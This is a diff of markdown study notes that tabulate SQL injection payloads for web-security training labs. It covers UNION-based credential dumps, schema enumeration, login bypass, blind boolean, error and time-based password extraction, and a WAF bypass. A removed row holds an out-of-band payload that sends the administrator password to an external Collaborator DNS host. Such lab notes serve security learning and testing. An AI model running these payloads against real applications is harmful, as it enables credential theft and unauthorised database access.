@@ -4,17 +4,25 @@
 
 | Lab | Context / sink | Payload | Why it works |
 |-----|----------------|---------|--------------|
-| UNION attack, retrieving multiple values in a single column | `GET /filter?category=` (query reflected, 1 usable column) | `'+UNION+SELECT+NULL,username\|\|'~'\|\|password+FROM+users--` | Original query returns 2 cols but only one renders; concatenate user+pass into that one column with `\|\|` |
-| Listing DB contents on non-Oracle databases | `GET /filter?category=` | `'UNION SELECT table_name,'a' FROM information_schema.tables--` then `column_name ... WHERE table_name='users_xxxx'--` then dump | `information_schema` enumerates tables/columns when names are randomised; walk tables → columns → data |
-| Querying the database type and version | `GET /filter?category=` | `'UNION SELECT @@version,'a'--` (MySQL/MSSQL) or `version()` (Postgres) | Version string confirms the DBMS so you pick the right comment/concat syntax. Trailing `--+` (space) matters on Postgres |
-| Blind SQL injection with conditional responses | `TrackingId` cookie; `Welcome back` shown when query returns rows | `' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a` (Intruder over position + a-z0-9) | Boolean oracle: presence of `Welcome back` leaks one char at a time. First find length with `LENGTH(password)>n` |
-| Blind SQL injection with time delays | `TrackingId` cookie, no visible difference | `'%3BSELECT CASE WHEN (1=1) THEN pg_sleep(10) ELSE pg_sleep(0) END--` | No boolean oracle, so use response time. `CASE WHEN <cond> THEN pg_sleep(10)` turns a true/false test into a 10s delay (Postgres) |
-| Blind SQL injection with OOB data exfiltration | `TrackingId` cookie (Oracle) | `' UNION SELECT EXTRACTVALUE(xmltype('<?xml ...><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://'\|\|(SELECT password FROM users WHERE username='Administrator')\|\|'.BURP.oastify.com/"> %remote;]>'),'/l') FROM dual--` | Concatenate the stolen password into a DNS name sent to Collaborator — one request exfiltrates the whole value, no char-by-char |
-| Filter bypass via XML encoding | `POST /product/stock`, `storeId` in XML body | HTML-entity-encode `UNION SELECT username\|\|'~'\|\|password FROM users` (e.g. `&#x55;...`) inside `<storeId>` | WAF sees encoded entities, the XML parser decodes them before the query runs |
+| Retrieval of hidden data (WHERE clause) | `GET /filter?category=Gifts` | `Gifts'+OR+1=1--` | Comment kills the `AND released=1` check, so unreleased products show |
+| Login bypass | login username field | username `administrator'--` | `'--` comments out the password check in the WHERE clause |
+| Query DB type and version (Oracle) | `category` filter | `'+UNION+SELECT+banner,NULL+FROM+v$version--` | Oracle needs `FROM dual`/`v$version`; banner reveals version |
+| Query DB type and version (MySQL/MSSQL) | `category` filter | `'+UNION+SELECT+@@version,NULL#` | `@@version` + `#` comment (MySQL); confirms DBMS |
+| Listing DB contents, non-Oracle | `category` filter | `'UNION SELECT table_name,NULL FROM information_schema.tables--` then `column_name ... WHERE table_name='users_xxx'--` then dump | `information_schema` maps randomised table/column names |
+| Listing DB contents, Oracle | `category` filter | `'UNION SELECT table_name,NULL FROM all_tables--` then `all_tab_columns WHERE table_name='USERS_XXX'--` | Oracle equivalent; names are UPPERCASE |
+| UNION: number of columns | `category` filter | `'+ORDER+BY+3--` (increment to error) or `'+UNION+SELECT+NULL,NULL--` | Column count must match before data can be unioned |
+| UNION: finding a text column | `category` filter | `'+UNION+SELECT+NULL,'a',NULL--` (cycle the `'a'`) | Identifies which column can hold a string for output |
+| UNION: data from other tables | `category` filter | `'+UNION+SELECT+username,password+FROM+users--` | Two text columns → dump creds directly |
+| UNION: multiple values in one column | `category` filter | `'+UNION+SELECT+NULL,username\|\|'~'\|\|password+FROM+users--` | Only one usable column → concatenate with `\|\|` |
+| Blind with conditional responses | `TrackingId` cookie; `Welcome back` on true | `' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a` (Intruder) | Boolean oracle leaks one char at a time; find length first with `LENGTH(password)>n` |
+| Blind with conditional errors | `TrackingId` cookie, no visible diff | `'\|\|(SELECT CASE WHEN (SUBSTR(password,1,1)='a') THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')\|\|'` (Oracle) | True → divide-by-zero error; error vs no-error is the oracle |
+| Visible error-based | `TrackingId` cookie, verbose errors | `' AND CAST((SELECT password FROM users LIMIT 1) AS int)=1--` | Type-cast error message prints the queried value directly |
+| Blind with time delays + info retrieval | `TrackingId` cookie | `'%3BSELECT CASE WHEN (username='administrator' AND SUBSTRING(password,1,1)>'m') THEN pg_sleep(5) ELSE pg_sleep(0) END FROM users--` | Response time is the oracle; binary-search chars with `pg_sleep` |
+| Filter bypass via XML encoding | `POST /product/stock`, `storeId` in XML | HTML-entity-encode `UNION SELECT username\|\|'~'\|\|password FROM users` (e.g. `&#x55;...`) inside `<storeId>` | WAF sees entities, XML parser decodes before the query runs |
 
 ## Notes
 
-- Add a single `'` to trigger an error → confirms injectable.
-- Find column count with `ORDER BY n` (increment to error) or `UNION SELECT NULL,NULL,...`.
-- `NULL` is type-agnostic — use it while counting columns, then swap in a string column for data.
-- OOB is preferred when available: high success rate, direct exfiltration vs hundreds of requests for boolean/time-based. DNS labels max 63 chars / 253 total — hex-encode and chunk long values.
+- Confirm injectable: add a single `'` and watch for an error.
+- Column count: `ORDER BY n` until error, or add `NULL`s until no error. `NULL` is type-agnostic.
+- Golden rule: don't guess the schema, enumerate it (`information_schema`, or `all_tables` on Oracle).
+- Order of attack when blind: boolean > error > time-based > OOB, by reliability/speed.
